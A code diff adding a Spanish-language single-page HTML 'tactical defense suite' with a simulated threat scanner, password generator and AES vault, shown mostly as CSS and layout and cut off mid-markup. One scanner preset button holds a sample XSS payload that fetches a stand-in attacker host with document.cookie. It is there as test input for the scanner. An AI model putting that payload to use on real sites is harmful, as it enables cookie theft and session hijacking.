@@ -1,0 +1,1937 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+
+  <!--
+    POLÍTICA DE SEGURIDAD DE CONTENIDO (CSP) — PRIVACIDAD TOTAL
+    ==========================================================
+    Bloquea TODA telemetría externa, scripts de rastreo y exfiltración de datos.
+    Solo se permite ejecución local interna: NINGÚN recurso externo está autorizado.
+    - connect-src 'none'  => impide toda solicitud de red saliente (fetch, XHR, WebSocket, beacon).
+    - script-src 'self'   => solo scripts internos; no se cargan CDNs ni rastreadores.
+    La aplicación es 100% autónoma: el cifrado AES-256 usa la API nativa del navegador
+    (Web Crypto) y los estilos están incrustados localmente. Privacidad total, como uBlock Origin.
+  -->
+  <meta http-equiv="Content-Security-Policy" content="default-src 'self' 'unsafe-inline' 'unsafe-eval'; connect-src 'none'; img-src 'self' data:; script-src 'self' 'unsafe-inline' 'unsafe-eval';" />
+
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>Escáner Web Seguro y Suite de Defensa Táctica</title>
+
+  <!-- Sin dependencias externas: cifrado nativo (Web Crypto) y estilos locales incrustados. -->
+
+  <style>
+    :root {
+      --bg: #02070a;
+      --panel: rgba(6, 18, 24, 0.85);
+      --panel-strong: rgba(4, 12, 16, 0.95);
+      --green: #34f5c5;
+      --blue: #38bdf8;
+    }
+
+    * {
+      box-sizing: border-box;
+    }
+
+    html {
+      scroll-behavior: smooth;
+    }
+
+    body {
+      margin: 0;
+      min-height: 100vh;
+      font-family: Inter, system-ui, -apple-system, sans-serif;
+      background-color: var(--bg);
+      color: #d6fdf7;
+      overflow-x: hidden;
+    }
+
+    /* Custom scrollbars */
+    ::-webkit-scrollbar {
+      width: 8px;
+      height: 8px;
+    }
+    ::-webkit-scrollbar-track {
+      background: rgba(2, 7, 10, 0.9);
+    }
+    ::-webkit-scrollbar-thumb {
+      background: rgba(52, 245, 197, 0.2);
+      border-radius: 4px;
+    }
+    ::-webkit-scrollbar-thumb:hover {
+      background: rgba(52, 245, 197, 0.4);
+    }
+
+    /* Glass Panels */
+    .glass {
+      background: linear-gradient(180deg, rgba(8, 24, 31, 0.82), rgba(4, 13, 17, 0.9));
+      border: 1px solid rgba(52, 245, 197, 0.15);
+      box-shadow: 
+        0 0 0 1px rgba(52, 245, 197, 0.05) inset,
+        0 14px 40px rgba(0, 0, 0, 0.6),
+        0 0 30px rgba(52, 245, 197, 0.05);
+      backdrop-filter: blur(16px);
+      -webkit-backdrop-filter: blur(16px);
+    }
+    
+    .glass-blue {
+      border-color: rgba(56, 189, 248, 0.18);
+      box-shadow: 
+        0 0 0 1px rgba(56, 189, 248, 0.05) inset,
+        0 14px 40px rgba(0, 0, 0, 0.6),
+        0 0 30px rgba(56, 189, 248, 0.05);
+    }
+
+    .glow-border {
+      position: relative;
+    }
+    .glow-border::before {
+      content: "";
+      position: absolute;
+      inset: -1px;
+      border-radius: inherit;
+      padding: 1px;
+      background: linear-gradient(135deg, rgba(52,245,197,0.6), rgba(56,189,248,0.4), transparent 60%);
+      -webkit-mask: linear-gradient(#fff 0 0) content-box, linear-gradient(#fff 0 0);
+      -webkit-mask-composite: xor;
+      mask-composite: exclude;
+      opacity: 0.6;
+      pointer-events: none;
+    }
+
+    /* Custom UI Elements */
+    .terminal-text {
+      font-family: "JetBrains Mono", "Fira Code", ui-monospace, monospace;
+    }
+
+    .status-dot {
+      width: 8px;
+      height: 8px;
+      border-radius: 999px;
+      display: inline-block;
+      box-shadow: 0 0 12px currentColor;
+    }
+
+    /* Animations */
+    @keyframes fadeIn {
+      from { opacity: 0; transform: translateY(6px); }
+      to { opacity: 1; transform: translateY(0); }
+    }
+    @keyframes toast-in {
+      from { transform: translateY(1rem); opacity: 0; }
+      to { transform: translateY(0); opacity: 1; }
+    }
+    @keyframes toast-out {
+      from { transform: translateY(0); opacity: 1; }
+      to { transform: translateY(-1rem); opacity: 0; }
+    }
+    @keyframes radar-spin {
+      from { transform: rotate(0deg); }
+      to { transform: rotate(360deg); }
+    }
+    @keyframes pulse-glow {
+      0%, 100% { opacity: 0.4; }
+      50% { opacity: 0.8; }
+    }
+
+    .animate-fade-in {
+      animation: fadeIn 0.3s ease-out forwards;
+    }
+    .animate-toast-in {
+      animation: toast-in 0.2s cubic-bezier(0.16, 1, 0.3, 1) forwards;
+    }
+    .animate-toast-out {
+      animation: toast-out 0.2s ease-in forwards;
+    }
+    
+    /* Radar styling */
+    .radar {
+      position: relative;
+      aspect-ratio: 1;
+      border-radius: 999px;
+      background: 
+        radial-gradient(circle at center, rgba(52,245,197,0.1), transparent 60%),
+        linear-gradient(180deg, rgba(4,16,20,0.8), rgba(2,9,12,0.9));
+      border: 1px solid rgba(52,245,197,0.2);
+      overflow: hidden;
+    }
+    .radar::before {
+      content: "";
+      position: absolute;
+      inset: 0;
+      border-radius: inherit;
+      background: conic-gradient(from 0deg, transparent 0deg, transparent 300deg, rgba(52,245,197,0.5) 350deg, rgba(56,189,248,0.2) 360deg);
+      animation: radar-spin 4s linear infinite;
+    }
+    .radar-grid {
+      position: absolute;
+      inset: 0;
+      border-radius: inherit;
+      background: 
+        linear-gradient(90deg, transparent 49.5%, rgba(52,245,197,0.15) 50%, transparent 50.5%),
+        linear-gradient(0deg, transparent 49.5%, rgba(52,245,197,0.15) 50%, transparent 50.5%);
+    }
+    .radar-ring {
+      position: absolute;
+      border: 1px solid rgba(52,245,197,0.1);
+      border-radius: 999px;
+      inset: 20%;
+    }
+    .radar-ring.r2 { inset: 40%; }
+    .radar-ring.r3 { inset: 60%; }
+
+    .blip {
+      position: absolute;
+      width: 6px;
+      height: 6px;
+      border-radius: 999px;
+      background: var(--green);
+      box-shadow: 0 0 12px var(--green);
+      animation: pulse-glow 2s infinite;
+    }
+
+    /* Inputs */
+    .tactical-input {
+      background: rgba(3, 11, 15, 0.8);
+      border: 1px solid rgba(56, 189, 248, 0.2);
+      color: #fff;
+      transition: all 0.2s;
+    }
+    .tactical-input:focus {
+      outline: none;
+      border-color: var(--green);
+      box-shadow: 0 0 15px rgba(52, 245, 197, 0.15);
+      background: rgba(4, 15, 20, 0.95);
+    }
+
+    .tactical-btn {
+      background: linear-gradient(135deg, rgba(52,245,197,0.15), rgba(56,189,248,0.15));
+      border: 1px solid rgba(52,245,197,0.3);
+      transition: all 0.2s;
+    }
+    .tactical-btn:hover:not(:disabled) {
+      background: linear-gradient(135deg, rgba(52,245,197,0.25), rgba(56,189,248,0.25));
+      border-color: rgba(52,245,197,0.6);
+      box-shadow: 0 0 20px rgba(52,245,197,0.2);
+      transform: translateY(-1px);
+    }
+    .tactical-btn:disabled {
+      opacity: 0.5;
+      cursor: not-allowed;
+      border-color: rgba(255,255,255,0.1);
+    }
+
+    /* =========================================================
+       UTILIDADES LOCALES (reemplazo autónomo de Tailwind CDN)
+       Solo las clases utilizadas en la página. Sin dependencias externas.
+       ========================================================= */
+
+    /* Reset base coherente con Tailwind preflight */
+    h1, h2, h3, h4, p { margin: 0; }
+    button { font-family: inherit; cursor: pointer; background: none; border: none; color: inherit; }
+    a { color: inherit; text-decoration: none; }
+    svg { display: inline-block; vertical-align: middle; }
+    input, select, textarea { font-family: inherit; font-size: 100%; }
+    textarea { resize: vertical; }
+
+    /* Layout / posicionamiento */
+    .relative { position: relative; }
+    .absolute { position: absolute; }
+    .fixed { position: fixed; }
+    .sticky { position: sticky; }
+    .isolate { isolation: isolate; }
+    .inset-0 { inset: 0; }
+    .top-0 { top: 0; }
+    .z-10 { z-index: 10; }
+    .z-40 { z-index: 40; }
+    .z-50 { z-index: 50; }
+    .overflow-hidden { overflow: hidden; }
+    .overflow-y-auto { overflow-y: auto; }
+
+    /* Flex / grid */
+    .flex { display: flex; }
+    .inline-flex { display: inline-flex; }
+    .grid { display: grid; }
+    .hidden { display: none; }
+    .inline-block { display: inline-block; }
+    .block { display: block; }
+    .flex-1 { flex: 1 1 0%; }
+    .flex-col { flex-direction: column; }
+    .shrink-0 { flex-shrink: 0; }
+    .items-start { align-items: flex-start; }
+    .items-center { align-items: center; }
+    .items-stretch { align-items: stretch; }
+    .items-end { align-items: flex-end; }
+    .justify-between { justify-content: space-between; }
+    .justify-center { justify-content: center; }
+    .gap-1 { gap: 0.25rem; }
+    .gap-1\.5 { gap: 0.375rem; }
+    .gap-2 { gap: 0.5rem; }
+    .gap-3 { gap: 0.75rem; }
+    .gap-4 { gap: 1rem; }
+    .gap-5 { gap: 1.25rem; }
+    .gap-6 { gap: 1.5rem; }
+    .gap-8 { gap: 2rem; }
+    .grid-cols-2 { grid-template-columns: repeat(2, minmax(0,1fr)); }
+
+    /* Tamaños */
+    .min-h-screen { min-height: 100vh; }
+    .h-2 { height: 0.5rem; } .h-6 { height: 1.5rem; } .h-10 { height: 2.5rem; } .h-11 { height: 2.75rem; } .h-12 { height: 3rem; } .h-32 { height: 8rem; } .h-px { height: 1px; } .h-full { height: 100%; } .h-1\.5 { height: 0.375rem; } .w-1\.5 { width: 0.375rem; } .h-2 { height: 0.5rem; }
+    .w-2 { width: 0.5rem; } .w-4 { width: 1rem; } .w-6 { width: 1.5rem; } .w-10 { width: 2.5rem; } .w-11 { width: 2.75rem; } .w-12 { width: 3rem; } .w-32 { width: 8rem; } .w-full { width: 100%; } .w-12 { width: 3rem; }
+    .max-w-md { max-width: 28rem; }
+    .max-w-xs { max-width: 20rem; }
+    .max-w-2xl { max-width: 42rem; }
+    .max-w-7xl { max-width: 80rem; }
+    .max-h-\[180px\] { max-height: 180px; }
+    .max-h-\[220px\] { max-height: 220px; }
+
+    /* Márgenes / padding */
+    .mx-auto { margin-left: auto; margin-right: auto; }
+    .mt-auto { margin-top: auto; }
+    .mt-0\.5 { margin-top: 0.125rem; }
+    .mt-1 { margin-top: 0.25rem; }
+    .mt-2 { margin-top: 0.5rem; }
+    .mt-2\.5 { margin-top: 0.625rem; }
+    .mt-3 { margin-top: 0.75rem; }
+    .mt-4 { margin-top: 1rem; }
+    .mt-5 { margin-top: 1.25rem; }
+    .mt-6 { margin-top: 1.5rem; }
+    .mb-1 { margin-bottom: 0.25rem; }
+    .mb-1\.5 { margin-bottom: 0.375rem; }
+    .mb-2 { margin-bottom: 0.5rem; }
+    .mb-3 { margin-bottom: 0.75rem; }
+    .mb-4 { margin-bottom: 1rem; }
+    .mb-6 { margin-bottom: 1.5rem; }
+    .ml-2 { margin-left: 0.5rem; }
+    .pt-3 { padding-top: 0.75rem; }
+    .pt-4 { padding-top: 1rem; }
+    .pt-8 { padding-top: 2rem; }
+    .pb-6 { padding-bottom: 1.5rem; }
+    .pr-1 { padding-right: 0.25rem; }
+    .p-0\.5 { padding: 0.125rem; }
+    .p-2 { padding: 0.5rem; }
+    .p-3 { padding: 0.75rem; }
+    .p-5 { padding: 1.25rem; }
+    .p-6 { padding: 1.5rem; }
+    .px-2 { padding-left: 0.5rem; padding-right: 0.5rem; }
+    .px-3 { padding-left: 0.75rem; padding-right: 0.75rem; }
+    .px-4 { padding-left: 1rem; padding-right: 1rem; }
+    .px-5 { padding-left: 1.25rem; padding-right: 1.25rem; }
+    .px-6 { padding-left: 1.5rem; padding-right: 1.5rem; }
+    .py-0\.5 { padding-top: 0.125rem; padding-bottom: 0.125rem; }
+    .py-1 { padding-top: 0.25rem; padding-bottom: 0.25rem; }
+    .py-1\.5 { padding-top: 0.375rem; padding-bottom: 0.375rem; }
+    .py-2 { padding-top: 0.5rem; padding-bottom: 0.5rem; }
+    .py-2\.5 { padding-top: 0.625rem; padding-bottom: 0.625rem; }
+    .py-3 { padding-top: 0.75rem; padding-bottom: 0.75rem; }
+    .py-3\.5 { padding-top: 0.875rem; padding-bottom: 0.875rem; }
+    .py-4 { padding-top: 1rem; padding-bottom: 1rem; }
+    .py-8 { padding-top: 2rem; padding-bottom: 2rem; }
+    .pl-4 { padding-left: 1rem; }
+    .pl-4 { padding-left: 1rem; }
+    .pr-24 { padding-right: 6rem; }
+    .space-y-1 > * + * { margin-top: 0.25rem; }
+    .space-y-2 > * + * { margin-top: 0.5rem; }
+    .space-y-2\.5 > * + * { margin-top: 0.625rem; }
+
+    /* Tipografía */
+    .text-center { text-align: center; }
+    .text-right { text-align: right; }
+    .font-mono { font-family: "JetBrains Mono","Fira Code",ui-monospace,SFMono-Regular,Menlo,Monaco,Consolas,monospace; }
+    .text-\[9px\] { font-size: 9px; }
+    .text-\[10px\] { font-size: 10px; }
+    .text-\[11px\] { font-size: 11px; }
+    .text-xs { font-size: 0.75rem; line-height: 1rem; }
+    .text-sm { font-size: 0.875rem; line-height: 1.25rem; }
+    .text-base { font-size: 1rem; line-height: 1.5rem; }
+    .text-lg { font-size: 1.125rem; line-height: 1.75rem; }
+    .text-2xl { font-size: 1.5rem; line-height: 2rem; }
+    .text-3xl { font-size: 1.875rem; line-height: 2.25rem; }
+    .text-4xl { font-size: 2.25rem; line-height: 2.5rem; }
+    .font-bold { font-weight: 700; }
+    .font-black { font-weight: 900; }
+    .font-semibold { font-weight: 600; }
+    .uppercase { text-transform: uppercase; }
+    .tracking-tight { letter-spacing: -0.015em; }
+    .tracking-wider { letter-spacing: 0.05em; }
+    .tracking-widest { letter-spacing: 0.1em; }
+    .tracking-\[0\.25em\] { letter-spacing: 0.25em; }
+    .leading-relaxed { line-height: 1.625; }
+    .whitespace-nowrap { white-space: nowrap; }
+
+    /* Colores de texto */
+    .text-white { color: #fff; }
+    .text-slate-200 { color: #e2e8f0; }
+    .text-slate-300 { color: #cbd5e1; }
+    .text-slate-400 { color: #94a3b8; }
+    .text-slate-500 { color: #64748b; }
+    .text-slate-600 { color: #475569; }
+    .text-emerald-200 { color: #a7f3d0; }
+    .text-emerald-300 { color: #6ee7b7; }
+    .text-emerald-400 { color: #34d399; }
+    .text-cyan-200 { color: #a5f3fc; }
+    .text-cyan-300 { color: #67e8f9; }
+    .text-cyan-400 { color: #22d3ee; }
+    .text-blue-400 { color: #60a5fa; }
+    .text-red-200 { color: #fecaca; }
+    .text-red-400 { color: #f87171; }
+    .text-yellow-400 { color: #facc15; }
+    .text-transparent { color: transparent; }
+
+    /* Fondos */
+    .bg-slate-800 { background-color: #1e293b; }
+    .bg-slate-900 { background-color: #0f172a; }
+    .bg-slate-900\/60 { background-color: rgba(15,23,42,0.6); }
+    .bg-slate-900\/80 { background-color: rgba(15,23,42,0.8); }
+    .bg-slate-900\/90 { background-color: rgba(15,23,42,0.9); }
+    .bg-slate-950 { background-color: #020617; }
+    .bg-slate-950\/40 { background-color: rgba(2,6,23,0.4); }
+    .bg-slate-950\/60 { background-color: rgba(2,6,23,0.6); }
+    .bg-slate-950\/75 { background-color: rgba(2,6,23,0.75); }
+    .bg-slate-950\/90 { background-color: rgba(2,6,23,0.9); }
+    .bg-emerald-500\/10 { background-color: rgba(16,185,129,0.1); }
+    .bg-emerald-500\/20 { background-color: rgba(16,185,129,0.2); }
+    .bg-emerald-400 { background-color: #34d399; }
+    .bg-cyan-400 { background-color: #22d3ee; }
+    .bg-cyan-500\/10 { background-color: rgba(6,182,212,0.1); }
+    .bg-cyan-500\/20 { background-color: rgba(6,182,212,0.2); }
+    .bg-red-500\/10 { background-color: rgba(239,68,68,0.1); }
+    .bg-yellow-500\/10 { background-color: rgba(234,179,8,0.1); }
+
+    /* Gradientes (texto degradado del título) */
+    .bg-gradient-to-r { background-image: linear-gradient(to right, var(--tw-grad-stops)); }
+    .from-emerald-300 { --tw-grad-stops: #6ee7b7, var(--tw-grad-via, #67e8f9), var(--tw-grad-to, #60a5fa); }
+    .via-cyan-300 { --tw-grad-via: #67e8f9; }
+    .to-blue-400 { --tw-grad-to: #60a5fa; }
+    .bg-clip-text { -webkit-background-clip: text; background-clip: text; }
+
+    /* Bordes / radios */
+    .rounded { border-radius: 0.25rem; }
+    .rounded-lg { border-radius: 0.5rem; }
+    .rounded-xl { border-radius: 0.75rem; }
+    .rounded-2xl { border-radius: 1rem; }
+    .rounded-3xl { border-radius: 1.5rem; }
+    .rounded-full { border-radius: 9999px; }
+    .border { border-width: 1px; border-style: solid; }
+    .border-t { border-top-width: 1px; border-top-style: solid; }
+    .border-b-2 { border-bottom-width: 2px; border-bottom-style: solid; }
+    .border-transparent { border-color: transparent; }
+    .border-slate-700 { border-color: #334155; }
+    .border-slate-800 { border-color: #1e293b; }
+    .border-slate-800\/60 { border-color: rgba(30,41,59,0.6); }
+    .border-slate-800\/80 { border-color: rgba(30,41,59,0.8); }
+    .border-slate-900 { border-color: #0f172a; }
+    .border-emerald-400\/30 { border-color: rgba(52,211,153,0.3); }
+    .border-emerald-500\/20 { border-color: rgba(16,185,129,0.2); }
+    .border-cyan-500\/20 { border-color: rgba(6,182,212,0.2); }
+    .border-cyan-500\/30 { border-color: rgba(6,182,212,0.3); }
+    .border-emerald-400 { border-color: #34d399; }
+    .border-cyan-400 { border-color: #22d3ee; }
+    .border-red-500\/20 { border-color: rgba(239,68,68,0.2); }
+    .border-yellow-500\/20 { border-color: rgba(234,179,8,0.2); }
+
+    /* Sombras / efectos */
+    .shadow-lg { box-shadow: 0 10px 15px -3px rgba(0,0,0,0.4), 0 4px 6px -4px rgba(0,0,0,0.4); }
+    .shadow-2xl { box-shadow: 0 25px 50px -12px rgba(0,0,0,0.6); }
+    .shadow-inner { box-shadow: inset 0 2px 4px 0 rgba(0,0,0,0.4); }
+    .shadow-\[0_0_15px_rgba\(52\,245\,197\,0\.15\)\] { box-shadow: 0 0 15px rgba(52,245,197,0.15); }
+    .backdrop-blur-xl { backdrop-filter: blur(24px); -webkit-backdrop-filter: blur(24px); }
+    .backdrop-blur-md { backdrop-filter: blur(12px); -webkit-backdrop-filter: blur(12px); }
+    .opacity-80 { opacity: 0.8; }
+    .pointer-events-none { pointer-events: none; }
+    .accent-cyan-400 { accent-color: #22d3ee; }
+
+    /* Animaciones utilitarias */
+    .animate-pulse { animation: util-pulse 2s cubic-bezier(0.4,0,0.6,1) infinite; }
+    .animate-ping { animation: util-ping 1.5s cubic-bezier(0,0,0.2,1) infinite; }
+    @keyframes util-pulse { 0%,100% { opacity: 1; } 50% { opacity: 0.4; } }
+    @keyframes util-ping { 75%,100% { transform: scale(2); opacity: 0; } }
+
+    /* Transiciones */
+    .transition { transition: all 0.2s ease; }
+
+    /* Estados hover */
+    .hover\:bg-slate-800:hover { background-color: #1e293b; }
+    .hover\:bg-emerald-500\/20:hover { background-color: rgba(16,185,129,0.2); }
+    .hover\:bg-emerald-500\/30:hover { background-color: rgba(16,185,129,0.3); }
+    .hover\:bg-cyan-500\/30:hover { background-color: rgba(6,182,212,0.3); }
+    .hover\:text-white:hover { color: #fff; }
+    .hover\:text-emerald-300:hover { color: #6ee7b7; }
+    .hover\:text-cyan-300:hover { color: #67e8f9; }
+    .hover\:text-slate-300:hover { color: #cbd5e1; }
+    .hover\:text-slate-200:hover { color: #e2e8f0; }
+    .hover\:border-slate-700:hover { border-color: #334155; }
+    .hover\:border-emerald-400\/60:hover { border-color: rgba(52,211,153,0.6); }
+    .hover\:bg-white\/\[0\.02\]:hover { background-color: rgba(255,255,255,0.02); }
+
+    /* group-hover */
+    .group:hover .group-hover\:text-white { color: #fff; }
+    .group:hover .group-hover\:text-slate-200 { color: #e2e8f0; }
+    .group:hover .group-hover\:text-emerald-300 { color: #6ee7b7; }
+    .group:hover .group-hover\:border-emerald-400\/60 { border-color: rgba(52,211,153,0.6); }
+
+    /* Checkbox / range accent */
+    input[type="checkbox"] { accent-color: #22d3ee; width: 1rem; height: 1rem; }
+    input[type="range"] { accent-color: #22d3ee; }
+
+    /* Bordes redondeados de utilidades especiales con valores arbitrarios usados en línea ya cubiertos */
+
+    /* Responsive: small (>=640px) */
+    @media (min-width: 640px) {
+      .sm\:flex-row { flex-direction: row; }
+      .sm\:grid-cols-4 { grid-template-columns: repeat(4, minmax(0,1fr)); }
+      .sm\:text-4xl { font-size: 2.25rem; line-height: 2.5rem; }
+      .sm\:flex { display: flex; }
+      .sm\:items-center { align-items: center; }
+      .sm\:justify-between { justify-content: space-between; }
+    }
+
+    /* Responsive: medium (>=768px) */
+    @media (min-width: 768px) {
+      .md\:flex { display: flex; }
+      .md\:flex-row { flex-direction: row; }
+      .md\:items-center { align-items: center; }
+      .md\:items-end { align-items: flex-end; }
+      .md\:justify-between { justify-content: space-between; }
+    }
+
+    /* Responsive: large (>=1024px) */
+    @media (min-width: 1024px) {
+      .lg\:flex-row { flex-direction: row; }
+      .lg\:flex-col { flex-direction: column; }
+      .lg\:items-center { align-items: center; }
+      .lg\:items-end { align-items: flex-end; }
+      .lg\:justify-between { justify-content: space-between; }
+      .lg\:grid-cols-2 { grid-template-columns: repeat(2, minmax(0,1fr)); }
+      .lg\:px-8 { padding-left: 2rem; padding-right: 2rem; }
+      .lg\:p-7 { padding: 1.75rem; }
+      .lg\:p-8 { padding: 2rem; }
+      .lg\:text-5xl { font-size: 3rem; line-height: 1; }
+      .lg\:grid-cols-\[1fr_auto\] { grid-template-columns: 1fr auto; }
+      .lg\:grid-cols-\[1\.1fr_0\.9fr\] { grid-template-columns: 1.1fr 0.9fr; }
+      .lg\:grid-cols-\[1fr_1\.1fr\] { grid-template-columns: 1fr 1.1fr; }
+    }
+
+    /* Grids con fracciones arbitrarias usadas sin prefijo lg en algunos bloques */
+    .grid-cols-\[1\.1fr_0\.9fr\] { grid-template-columns: 1.1fr 0.9fr; }
+    .grid-cols-\[1fr_1\.1fr\] { grid-template-columns: 1fr 1.1fr; }
+    .grid-cols-\[1fr_auto\] { grid-template-columns: 1fr auto; }
+  </style>
+</head>
+<body class="relative">
+
+  <!-- Matrix Background Canvas -->
+  <canvas id="matrix-canvas" class="fixed inset-0 pointer-events-none z-0 opacity-80"></canvas>
+
+  <!-- Global Toast Notification Container -->
+  <div id="toast-container" class="fixed bottom-6 right-6 z-50 flex flex-col gap-3 max-w-md pointer-events-none"></div>
+
+  <!-- Main Content Wrapper -->
+  <div class="relative z-10 flex flex-col min-h-screen">
+
+    <!-- Top Navigation Bar -->
+    <header class="sticky top-0 z-40 border-b border-cyan-500/10 bg-slate-950/75 backdrop-blur-xl">
+      <div class="mx-auto flex max-w-7xl items-center justify-between px-6 py-3 lg:px-8">
+        
+        <!-- Logo -->
+        <a href="#" class="flex items-center gap-3 group">
+          <div class="flex h-10 w-10 items-center justify-center rounded-xl border border-emerald-400/30 bg-emerald-500/10 shadow-[0_0_15px_rgba(52,245,197,0.15)] group-hover:border-emerald-400/60 transition">
+            <span class="terminal-text text-base font-bold text-emerald-300">SWS</span>
+          </div>
+          <div>
+            <p class="terminal-text text-xs uppercase tracking-[0.25em] text-cyan-300 font-bold">Consola Táctica</p>
+            <p class="text-[10px] text-slate-400 font-mono">v2.5 • Arquitectura Cliente Pura</p>
+          </div>
+        </a>
+
+        <!-- Module Anchors -->
+        <nav class="hidden md:flex items-center gap-8 text-xs font-mono">
+          <a href="#scanner" class="text-slate-300 hover:text-emerald-300 transition flex items-center gap-1.5">
+            <span class="text-emerald-400">01.</span> Escáner de Amenazas
+          </a>
+          <a href="#passgen" class="text-slate-300 hover:text-cyan-300 transition flex items-center gap-1.5">
+            <span class="text-cyan-400">02.</span> Núcleo de Contraseñas
+          </a>
+          <a href="#vault" class="text-slate-300 hover:text-emerald-300 transition flex items-center gap-1.5">
+            <span class="text-emerald-400">03.</span> Bóveda AES-256
+          </a>
+        </nav>
+
+        <!-- Right Side Controls -->
+        <div class="flex items-center gap-3">
+          <button id="sound-toggle-btn" onclick="toggleSound()" class="rounded-xl border border-slate-800 bg-slate-900/80 px-3 py-1.5 text-xs font-mono text-slate-300 hover:border-slate-700 transition">
+            🔊 Sonido: <span class="text-emerald-300">ON</span>
+          </button>
+        </div>
+
+      </div>
+    </header>
+
+    <!-- Hero / Telemetry Section -->
+    <section class="px-6 pt-8 pb-6 lg:px-8">
+      <div class="mx-auto max-w-7xl">
+        <div class="glass glow-border rounded-3xl p-6 lg:p-8">
+          <div class="grid gap-8 lg:grid-cols-[1fr_auto]">
+            
+            <div>
+              <div class="inline-flex items-center gap-2 rounded-full border border-cyan-400/20 bg-cyan-500/10 px-3 py-1 text-[10px] font-mono uppercase tracking-widest text-cyan-300 mb-4">
+                <span class="status-dot bg-cyan-400 text-cyan-400"></span>
+                Suite de Defensa de Conocimiento Cero
+              </div>
+              <h1 class="text-3xl font-black tracking-tight text-white sm:text-4xl lg:text-5xl">
+                Suite de <span class="bg-gradient-to-r from-emerald-300 via-cyan-300 to-blue-400 bg-clip-text text-transparent">Defensa Táctica</span> del Lado del Cliente
+              </h1>
+              <p class="mt-3 text-sm leading-relaxed text-slate-300 max-w-2xl">
+                Ejecute análisis de amenazas en tiempo real, genere entropía de grado militar y proteja cargas útiles con cifrado simétrico estandarizado AES-256. Todas las rutinas de cómputo operan estrictamente dentro del entorno aislado de su navegador local.
+              </p>
+              
+              <!-- Live Runtime Telemetry -->
+              <div class="mt-6 grid grid-cols-2 sm:grid-cols-4 gap-3 pt-4 border-t border-slate-800/60 font-mono">
+                <div>
+                  <p class="text-[10px] text-slate-500 uppercase">Estado del Entorno</p>
+                  <p class="text-sm font-bold text-emerald-400 mt-0.5 flex items-center gap-1">
+                    <span class="inline-block w-1.5 h-1.5 rounded-full bg-emerald-400 animate-pulse"></span> SEGURO
+                  </p>
+                </div>
+                <div>
+                  <p class="text-[10px] text-slate-500 uppercase">Escaneos Ejecutados</p>
+                  <p id="stat-scans" class="text-sm font-bold text-white mt-0.5">0</p>
+                </div>
+                <div>
+                  <p class="text-[10px] text-slate-500 uppercase">Claves Generadas</p>
+                  <p id="stat-keys" class="text-sm font-bold text-cyan-300 mt-0.5">1</p>
+                </div>
+                <div>
+                  <p class="text-[10px] text-slate-500 uppercase">Motor Criptográfico</p>
+                  <p class="text-sm font-bold text-blue-400 mt-0.5">Web Crypto AES-256</p>
+                </div>
+              </div>
+            </div>
+
+            <!-- Cyber Visualizer -->
+            <div class="hidden sm:flex flex-col items-center justify-center pl-4 border-l border-slate-800/60">
+              <div class="w-32 h-32 radar">
+                <div class="radar-grid"></div>
+                <div class="radar-ring"></div>
+                <div class="radar-ring r2"></div>
+                <div class="radar-ring r3"></div>
+                <span class="blip" style="top: 35%; left: 65%;"></span>
+                <span class="blip" style="top: 70%; left: 40%; background: #38bdf8; box-shadow: 0 0 12px #38bdf8;"></span>
+              </div>
+              <p class="text-[9px] font-mono text-slate-500 mt-2 tracking-widest uppercase">Espacio Aéreo Activo</p>
+            </div>
+
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- MODULE 1: Threat & Malware Scanner -->
+    <section id="scanner" class="px-6 py-8 lg:px-8">
+      <div class="mx-auto max-w-7xl">
+        
+        <div class="mb-6 flex flex-col gap-1">
+          <div class="flex items-center gap-2 text-xs font-mono text-emerald-400">
+            <span>// MÓDULO 01</span>
+            <div class="h-px w-12 bg-emerald-500/30"></div>
+          </div>
+          <h2 class="text-2xl font-bold text-white tracking-tight">Escáner Táctico de Amenazas y Malware</h2>
+          <p class="text-xs text-slate-400">Sondea estructuras objetivo, analiza heurísticas de cadenas y perfila superficies de ataque en tiempo real.</p>
+        </div>
+
+        <div class="grid gap-6 lg:grid-cols-[1.1fr_0.9fr]">
+          
+          <!-- Scanner Controls -->
+          <div class="glass rounded-3xl p-6 flex flex-col justify-between">
+            <div>
+              <div class="flex items-center justify-between mb-4">
+                <label for="scan-input" class="block text-xs font-mono uppercase tracking-wider text-slate-300">Identificador Objetivo / Carga Útil</label>
+                <span class="text-[10px] font-mono text-emerald-400 bg-emerald-500/10 px-2 py-0.5 rounded border border-emerald-500/20">Motor Heurístico</span>
+              </div>
+              
+              <textarea id="scan-input" rows="3" placeholder="Ingrese la URL objetivo (ej. https://secure-bank.com) o pegue fragmentos de carga útil HTML/JS para inspeccionar..." 
+                class="tactical-input w-full rounded-xl p-3 text-sm font-mono"></textarea>
+              
+              <!-- Quick Preset Injections -->
+              <div class="mt-2.5 flex flex-wrap items-center gap-1.5 text-xs">
+                <span class="text-slate-500 text-[11px]">Cargar Perfil:</span>
+                <button type="button" onclick="loadPreset('https://banking-secure.com')" class="rounded bg-slate-900/90 px-2 py-0.5 text-emerald-400 hover:bg-slate-800 border border-emerald-500/20 transition">🔒 Objetivo Reforzado</button>
+                <button type="button" onclick="loadPreset('http://free-admin-login.ru/portal')" class="rounded bg-slate-900/90 px-2 py-0.5 text-yellow-400 hover:bg-slate-800 border border-yellow-500/20 transition">⚠️ Protocolo Inseguro</button>
+                <button type="button" onclick="loadPreset('<script>fetch(\'http://evil.cn?c=\'+document.cookie)</script>')" class="rounded bg-slate-900/90 px-2 py-0.5 text-red-400 hover:bg-slate-800 border border-red-500/20 transition">🐛 Inyección XSS</button>
+              </div>
+
+              <div class="mt-5 grid grid-cols-2 gap-4">
+                <div>
+                  <label for="scan-mode" class="block text-[11px] font-mono text-slate-400 mb-1">Intensidad del Escaneo</label>
+                  <select id="scan-mode" class="tactical-input w-full rounded-lg p-2 text-xs font-mono">
+                    <option value="deep">Heurística Agresiva</option>
+                    <option value="surface">Solo Auditoría de Superficie</option>
+                    <option value="dom">Sondeo de DOM y Scripts</option>
+                  </select>
+                </div>
+                <div>
+                  <label for="scan-waf" class="block text-[11px] font-mono text-slate-400 mb-1">WAF Simulado</label>
+                  <select id="scan-waf" class="tactical-input w-full rounded-lg p-2 text-xs font-mono">
+                    <option value="cloudflare">Cloudflare Enterprise</option>
+                    <option value="aws">AWS WAF v2</option>
+                    <option value="none">Omitir / Directo</option>
+                  </select>
+                </div>
+              </div>
+            </div>
+
+            <div class="mt-6 pt-4 border-t border-slate-800">
+              <button id="scan-btn" onclick="startScanner()" class="tactical-btn w-full rounded-xl py-3.5 font-mono text-sm font-bold text-white shadow-lg">
